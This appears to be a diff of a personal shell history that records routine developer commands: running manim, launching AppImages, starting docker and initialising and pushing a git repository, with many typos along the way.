+cls
+uv add numpy 
+cls
+manim -pql main.py CreateCircle
+cd Manimm 
+cd Manim
+cd `Manim /`
+cls
+manim -pql main.py CreateCircle
+cs
+cls
+export PYTHONPATH=$PYTHONPATH:$(pwd)
+rm -rf manin-test/
+apex
+apex wakeup 
+cd downloads
+cd Downloads/
+cls
+ls
+sudo +x  Obsidian-1.15.0.AppImage  
+./Obsidian-1.15.0.AppImage  
+./OpenIDEA_0.1.40_aarch64.AppImage  
+sudo ./OpenIDEA_0.1.40_aarch64.AppImage  
+cd Downloads/
+chmod +x ./OpenIDEA_0.1.40_aarch64.AppImage  
+cls
+c./OpenIDEA_0.1.40_aarch64.AppImage  
+./OpenIDEA_0.1.40_aarch64.AppImage  
+nvim Downloads/O
+cd Downloads/o
+cd Downloads/O
+cls
+cd Downloads/O
+rm -rf llms.md
+ck
+cd Downloads/O
+z .
+zed .
+systemctl start docker 
+docker ps 
+dps -a
+echo "# Backup" >> README.md<\n>git init<\n>git add README.md<\n>git commit -m "first commit"<\n>git branch -M main<\n>git remote add origin https://github.com/rhito-oss/Backup.git<\n>git push -u origin main
+agy 
+cks
+cd0
+cd 0
+cd Downloads/O/Dev
+cls
+cls
